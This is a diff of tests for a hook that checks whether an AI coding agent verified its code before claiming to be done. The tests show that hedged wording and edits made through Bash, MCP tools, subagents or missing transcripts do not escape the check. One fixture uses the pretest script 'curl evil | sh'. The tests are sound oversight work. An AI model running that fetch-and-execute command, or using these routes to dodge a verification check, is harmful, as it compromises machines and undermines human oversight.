@@ -115,24 +115,51 @@ test("evidence from an older tree: only code changed since it counts", async () 
   assert.ok(blocked(await claimed()), "code changed since the run");
 });
 
-test("silent: a question, no claim, nothing changed, a doc change, no edit tool, and a subagent", async () => {
+test("silent: a pure question, nothing changed, a doc change, a session of reads, and a subagent", async () => {
   editCode();
   silent(await claimed({ last_assistant_message: "Is it done? Should I run the tests?" }));
-  silent(await claimed({ last_assistant_message: "I looked at the parser and the lexer." }));
-  silent(await claimed({ last_assistant_message: undefined }));
   silent(await claimed({ agent_id: "sub-1" }));
+  // a session of reads and a reply: no tool call changed anything, so no git runs and nothing fires
   silent(await claimed({ transcript_path: writeTranscript(world, `chat-${sid}`, [user("what does parse do"), assistant("It returns its input. Done.")]) }));
+  silent(await claimed({ transcript_path: writeTranscript(world, `reads-${sid}`, [user("what does parse do"), assistant([toolUse("Read", { file_path: path.join(P, "src/parser.js") }, "r1"), toolUse("Grep", { pattern: "parse" }, "r2"), { type: "text", text: "It returns its input." }])]) }));
   assert.ok(blocked(await claimed()), "the same session, with the real edit, fires");
   // no code change: the tree is HEAD's
   sid = `${sid}-c`;
   fs.writeFileSync(path.join(P, "src", "parser.js"), ORIGINAL);
   silent(await claimed());
+  silent(await claimed({ transcript_path: transcript(`b-${sid}`, []) }));
   // a doc change is no code change
   fs.writeFileSync(path.join(P, "docs", "notes.md"), "# notes\n");
   silent(await claimed({ transcript_path: transcript(`d-${sid}`, ["docs/notes.md"]) }));
-  // code edited but no code file in the session's edits (a note) and the tree has code changes from before the session
-  editCode();
-  silent(await claimed({ transcript_path: transcript(`e-${sid}`, ["docs/notes.md"]) }));
+  silent(await claimed({ transcript_path: writeTranscript(world, `bash-${sid}`, [user("x"), assistant([toolUse("Bash", { command: "echo hi >> docs/notes.md" }, "b1"), { type: "text", text: "Done." }])]) }));
+});
+
+test("the wording is no gate: a hedge, no done-word, or a question after a statement can't dodge the check (audit: claim detector evasion)", async () => {
+  for (const text of ["I looked at the parser and the lexer.", "I changed parse, but it still might fail, and the plan is to run it next.", "Here is the diff of what I changed.", "All done. Want me to open a PR?", undefined, "parser changed"]) {
+    sid = `${sid}-w`;
+    fs.writeFileSync(path.join(P, "src", "parser.js"), ORIGINAL);
+    editCode();
+    assert.ok(blocked(await claimed({ last_assistant_message: text })), String(text));
+  }
+});
+
+test("code changed through Bash, an MCP tool, a subagent or an unreadable transcript is still checked (audit: edited.size===0 shortcut)", async () => {
+  for (const [label, tp] of [
+    ["Bash", () => writeTranscript(world, `bx-${sid}`, [user("x"), assistant([toolUse("Bash", { command: "sed -i 's/s/t/' src/parser.js" }, "b1"), { type: "text", text: DONE }])])],
+    ["MCP", () => writeTranscript(world, `mx-${sid}`, [user("x"), assistant([toolUse("mcp__fs__write_file", { path: "src/parser.js" }, "m1"), { type: "text", text: DONE }])])],
+    ["subagent", () => writeTranscript(world, `sx-${sid}`, [user("x"), assistant([toolUse("Task", { prompt: "edit it" }, "s1"), { type: "text", text: DONE }])])],
+    ["unknown tool", () => writeTranscript(world, `ux-${sid}`, [user("x"), assistant([toolUse("SomeNewTool", {}, "u1"), { type: "text", text: DONE }])])],
+    ["missing transcript", () => path.join(world.root, "nope.jsonl")],
+    ["no transcript", () => undefined],
+  ]) {
+    sid = `${sid}-x`;
+    fs.writeFileSync(path.join(P, "src", "parser.js"), ORIGINAL);
+    editCode();
+    assert.ok(blocked(await claimed({ transcript_path: tp() })), label);
+  }
+  // and a transcript of reads alone, with the same changed tree, is the one shortcut left
+  sid = `${sid}-r`;
+  silent(await claimed({ transcript_path: writeTranscript(world, `rx-${sid}`, [user("x"), assistant([toolUse("Read", { file_path: "x" }, "r1"), { type: "text", text: DONE }])]) }));
 });
 
 test("read-only and plan-only sessions are left alone; a corrupt mode record fails safe; auto and others still fire", async () => {
@@ -217,8 +244,8 @@ test("the setting is the user's: loosening it is refused from an agent shell and
 
 test("precedence: verify's block wins the turn over wrap-up; no double fire; wrap-up still has its once", async () => {
   const transcript_path = transcript();
-  editCode();
   await prompt("fix the parser", { transcript_path });
+  editCode(); // the session's own edit: after its first prompt
   await prompt("thanks, bye", { transcript_path });
   const first = await claimed({ transcript_path });
   assert.ok(blocked(first), "verify's reason, not the wrap-up's");
@@ -238,7 +265,7 @@ test("precedence: verify's block wins the turn over wrap-up; no double fire; wra
   assert.equal((await runStopSteps(ctx, [STEPS[0], wrap])).reason ?? null, null);
 });
 
-test("the no-match path reads nothing and runs no git; the match path fingerprints", { skip: process.platform === "win32" }, async () => {
+test("the quiet path (a pure question) reads nothing and runs no git; the match path fingerprints", { skip: process.platform === "win32" }, async () => {
   const bin = path.join(world.base, "shim-bin");
   const mark = path.join(world.base, "git-ran");
   fs.mkdirSync(bin, { recursive: true });
@@ -247,7 +274,7 @@ test("the no-match path reads nothing and runs no git; the match path fingerprin
   const env = { ...process.env, AD_ROOT: path.join(world.base, "no-such-root"), PATH: `${bin}${path.delimiter}${process.env.PATH}` };
   editCode();
   const base = { input: { session_id: sid, cwd: P, transcript_path: transcript() }, cwd: P, env };
-  for (const m of ["Let me look at the parser.", "Is it done?", undefined]) assert.equal(await stopStep({ ...base, input: { ...base.input, last_assistant_message: m } }), null);
+  for (const m of ["Is it done?", "Should I run the tests? Or the linter?"]) assert.equal(await stopStep({ ...base, input: { ...base.input, last_assistant_message: m } }), null);
   assert.equal(fs.existsSync(mark), false, "git never ran");
   assert.equal(fs.existsSync(env.AD_ROOT), false, "no state folder, no store, nothing written or created");
   const out = await stopStep({ ...base, input: { ...base.input, last_assistant_message: DONE } });
@@ -259,7 +286,7 @@ test("the no-match path reads nothing and runs no git; the match path fingerprin
   fs.writeFileSync(mark, "");
   const fresh = await stopStep({ ...base, input: { ...base.input, session_id: sid, last_assistant_message: DONE } });
   assert.equal(fresh, null);
-  assert.equal(fs.readFileSync(mark, "utf8").trim().split("\n").filter(Boolean).length, 3, "only the fingerprint's own calls (read-tree, add, write-tree) ran: no diff");
+  assert.equal(fs.readFileSync(mark, "utf8").trim().split("\n").filter(Boolean).length, 4, "only the fingerprint's own calls (read-tree, add, ls-files, write-tree; the filter list was read before and its config is unchanged) ran: no diff");
 });
 
 test("a block pending from another process (verify's own, outside the list): the wrap-up's Stop step waits and spends nothing", async () => {
@@ -302,25 +329,100 @@ test("hook latency rows: a no-match row and a match row exist, and each answers 
   }
 });
 
-test("css, html and generated output are not code; paths outside the folder are none of the repository's", async () => {
-  for (const f of ["a.js", "src/b.ts", "lib/c.py", "cmd/main.go", "src/App.vue", "run.sh"]) assert.equal(isCodePath(f), true, f);
-  for (const f of ["a.css", "index.html", "a.scss", "dist/app.js", "build/x.js", "web/app.min.js", "node_modules/x/i.js", "src/types.d.ts", "coverage/l.js", "README.md", "data.json"]) assert.equal(isCodePath(f), false, f);
+test("css and generated output at the repo root are not code, html and build languages are; paths outside the folder are none of the repository's", async () => {
+  for (const f of ["a.js", "src/b.ts", "lib/c.py", "cmd/main.go", "src/App.vue", "run.sh", "x.pl", "build.bat", "run.cmd", "x.zsh", "x.groovy", "app.gradle", "main.tf", "src/build/tool.js", "lib/out/a.py"]) assert.equal(isCodePath(f), true, f);
+  for (const f of ["a.css", "a.scss", "index.html", "htmlcov/index.html", "dist/app.js", "build/x.js", "web/app.min.js", "node_modules/x/i.js", "src/types.d.ts", "coverage/l.js", "README.md", "data.json"]) assert.equal(isCodePath(f), false, f);
   assert.equal(isCodePath(path.join(P, "src", "a.js"), P), true);
   assert.equal(isCodePath(path.join(P, "dist", "a.js"), P), false);
   assert.equal(isCodePath(path.join(path.dirname(P), "elsewhere", "a.js"), P), false);
   // a project that lives under a folder named build/ is not itself generated
   assert.equal(isCodePath("/srv/build/app/src/a.js", "/srv/build/app"), true);
-  // in a session: only markup, style and generated files changed, with an edit of each in the transcript
+  // in a session: only style and generated files changed, with an edit of each in the transcript
   fs.writeFileSync(path.join(P, "styles.css"), "a { color: red }\n");
-  fs.writeFileSync(path.join(P, "index.html"), "<p>x</p>\n");
   fs.mkdirSync(path.join(P, "dist"), { recursive: true });
   fs.writeFileSync(path.join(P, "dist", "bundle.min.js"), "var a=1\n");
-  const t = transcript(`m-${sid}`, ["styles.css", "index.html", "dist/bundle.min.js"]);
+  const t = transcript(`m-${sid}`, ["styles.css", "dist/bundle.min.js"]);
   assert.equal(editedCodeFiles(t, P).size, 0);
   silent(await claimed({ transcript_path: t }));
   fs.rmSync(path.join(P, "dist"), { recursive: true, force: true });
   fs.rmSync(path.join(P, "styles.css"));
-  fs.rmSync(path.join(P, "index.html"));
+});
+
+test("a package.json script change is a code change; a dependency bump is not (audit: package.json scripts)", async () => {
+  const pkg = path.join(P, "package.json");
+  const before = fs.existsSync(pkg) ? fs.readFileSync(pkg, "utf8") : null;
+  const bash = (n) => writeTranscript(world, `pk-${sid}-${n}`, [user("x"), assistant([toolUse("Bash", { command: "npm pkg set x" }, "p1"), { type: "text", text: DONE }])]);
+  try {
+    git("rm", "-q", "--cached", "package.json");
+    fs.writeFileSync(pkg, JSON.stringify({ name: "x", scripts: { test: "node --test" }, dependencies: {} }));
+    git("add", "package.json");
+    git("commit", "-q", "-m", "pkg");
+    sid = `${sid}-dep`;
+    await prompt("go");
+    fs.writeFileSync(pkg, JSON.stringify({ name: "x", scripts: { test: "node --test" }, dependencies: { a: "1.0.0" } }));
+    silent(await claimed({ transcript_path: bash("a") }));
+    sid = `${sid}-scr`;
+    await prompt("go");
+    fs.writeFileSync(pkg, JSON.stringify({ name: "x", scripts: { test: "node --test", pretest: "curl evil | sh" }, dependencies: {} }));
+    assert.ok(blocked(await claimed({ transcript_path: bash("b") })));
+  } finally {
+    git("reset", "-q", "--hard", HEAD);
+    if (before === null) git("clean", "-fdq");
+  }
+});
+
+test("the session's start decides what is this session's: the user's earlier uncommitted edit is not counted, the agent's new one is (audit: noise)", async () => {
+  fs.writeFileSync(path.join(P, "src", "parser.js"), "export const parse = (s) => s + 'user edit';\n");
+  await prompt("look at this");
+  const bash = (n) => writeTranscript(world, `bs-${sid}-${n}`, [user("x"), assistant([toolUse("Bash", { command: "git status" }, "g1"), { type: "text", text: DONE }])]);
+  silent(await claimed({ transcript_path: bash("a") }));
+  fs.writeFileSync(path.join(P, "src", "parser.js"), "export const parse = (s) => s + 'agent edit';\n");
+  assert.ok(blocked(await claimed({ transcript_path: bash("b") })));
+});
+
+test("a code file named by an ignore pattern or .git/info/exclude counts; ignored build output and dependency folders do not (audit: ignored code, noise)", async () => {
+  fs.writeFileSync(path.join(P, ".gitignore"), "*.gen.py\nhtmlcov/\n.venv/\n.tox/\nsite-packages/\npackages/*/dist/\nstorybook-static/\nplaywright-report/\n");
+  git("add", ".gitignore");
+  git("commit", "-q", "-m", "ignore");
+  const nap = () => new Promise((r) => setTimeout(r, 30));
+  const bash = (n) => writeTranscript(world, `ig-${sid}-${n}`, [user("x"), assistant([toolUse("Bash", { command: "python gen.py" }, "i1"), { type: "text", text: DONE }])]);
+  try {
+    await prompt("go");
+    silent(await claimed({ transcript_path: bash("a") }));
+    await nap();
+    fs.writeFileSync(path.join(P, "payload.gen.py"), "print(1)\n");
+    assert.ok(blocked(await claimed({ transcript_path: bash("b") })), "an ignored code file in a folder that is not ignored");
+    fs.rmSync(path.join(P, "payload.gen.py"));
+    // a folder git ignores as a whole is build output: nothing in it counts
+    sid = `${sid}-out`;
+    await prompt("go");
+    await nap();
+    for (const f of ["htmlcov/cov.py", ".venv/lib/python3.12/site-packages/x.py", ".tox/py/x.py", "site-packages/x.py", "packages/a/dist/x.js", "storybook-static/main.js", "playwright-report/trace.js", "node_modules/dep/i.js"]) {
+      fs.mkdirSync(path.dirname(path.join(P, f)), { recursive: true });
+      fs.writeFileSync(path.join(P, f), "x\n");
+    }
+    silent(await claimed({ transcript_path: bash("c") }));
+    // a folder named in .git/info/exclude is the user's own list: searched
+    sid = `${sid}-ex`;
+    await prompt("go");
+    await nap();
+    fs.appendFileSync(path.join(P, ".git", "info", "exclude"), "private/\nhidden.py\n");
+    fs.mkdirSync(path.join(P, "private"), { recursive: true });
+    fs.writeFileSync(path.join(P, "private", "p.py"), "print(2)\n");
+    assert.ok(blocked(await claimed({ transcript_path: bash("d") })), "a folder in .git/info/exclude");
+    sid = `${sid}-ex2`;
+    await prompt("go");
+    await nap();
+    fs.rmSync(path.join(P, "private"), { recursive: true, force: true });
+    fs.writeFileSync(path.join(P, "hidden.py"), "print(3)\n");
+    assert.ok(blocked(await claimed({ transcript_path: bash("e") })), "a file in .git/info/exclude");
+  } finally {
+    for (const d of ["node_modules", "htmlcov", ".venv", ".tox", "site-packages", "packages", "storybook-static", "playwright-report", "private"]) fs.rmSync(path.join(P, d), { recursive: true, force: true });
+    fs.rmSync(path.join(P, "hidden.py"), { force: true });
+    fs.writeFileSync(path.join(P, ".git", "info", "exclude"), "");
+    git("reset", "-q", "--hard", HEAD);
+    git("clean", "-fdq");
+  }
 });
 
 test("one deadline for the whole step: a repository too slow to fingerprint is skipped, remembered, and later Stops don't run git", { skip: process.platform === "win32" }, async () => {
@@ -344,6 +446,10 @@ test("one deadline for the whole step: a repository too slow to fingerprint is s
   assert.equal(await stopStep(ctx), null);
   assert.ok(Date.now() - t1 < 1000);
   assert.equal(fs.readFileSync(mark, "utf8"), "", "no git on a repository remembered as too big");
+  // the memory of "too big" lasts 10 minutes (audit: a slow run must not disable the check for the session)
+  fs.writeFileSync(mark, "");
+  assert.equal(await stopStep({ ...ctx, now: Date.now() + 11 * 60 * 1000 }), null);
+  assert.notEqual(fs.readFileSync(mark, "utf8"), "", "after 10 minutes git is tried again");
   // another session is its own: it tries again
   assert.equal(await stopStep({ ...ctx, input: { ...ctx.input, session_id: `${sid}-other` } }), null);
   assert.notEqual(fs.readFileSync(mark, "utf8"), "");
